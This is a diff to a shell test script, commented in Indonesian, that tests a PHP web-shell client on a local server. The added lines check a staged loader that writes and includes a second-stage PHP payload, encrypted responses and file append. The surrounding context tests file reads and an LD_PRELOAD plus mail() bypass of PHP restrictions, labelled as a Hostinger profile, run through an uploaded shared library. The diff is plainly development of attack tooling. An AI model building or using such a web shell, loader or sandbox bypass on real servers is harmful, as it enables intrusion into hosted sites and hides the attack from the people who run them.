@@ -100,6 +100,18 @@ printf 'abcdefghij' > "$ROOT/tmp/r.txt"
 OUT=$($CLIENT -u "$URL" read "$ROOT/tmp/r.txt" --range 2:4)
 [ "$OUT" = "cdef" ] && pass "read offset:length" || fail "range: $OUT"
 
+say "3c. loader bertahap, respons terenkripsi, append"
+cp loader.php "$WEB/loader.php"
+LURL="http://127.0.0.1:$PORT/loader.php"
+$CLIENT -u "$LURL" write "$ROOT/tmp/stage2.php" --data decept.php >/dev/null
+OUT=$($CLIENT -u "$LURL" stage "$ROOT/tmp/stage2.php")
+echo "$OUT" | grep -q '"php"' && pass "loader menulis+menginclude stage2" || fail "loader: $OUT"
+OUT=$($CLIENT -u "$URL" --enc probe)
+echo "$OUT" | grep -q '"php"' && pass "respons terenkripsi" || fail "enc: $OUT"
+$CLIENT -u "$URL" write "$ROOT/tmp/ap.txt" --data decept.key >/dev/null
+$CLIENT -u "$URL" append "$ROOT/tmp/ap.txt" --data decept.key >/dev/null
+[ "$(wc -c < "$ROOT/tmp/ap.txt")" = "$(( $(wc -c < decept.key) * 2 ))" ] && pass "append" || fail "append"
+
 say "4. bypass LD_PRELOAD + mail() (profil Hostinger)"
 $CLIENT -u "$URL" bypass "id > $ROOT/tmp/bypass-proof.txt" --data bypass.so >/dev/null
 sleep 1
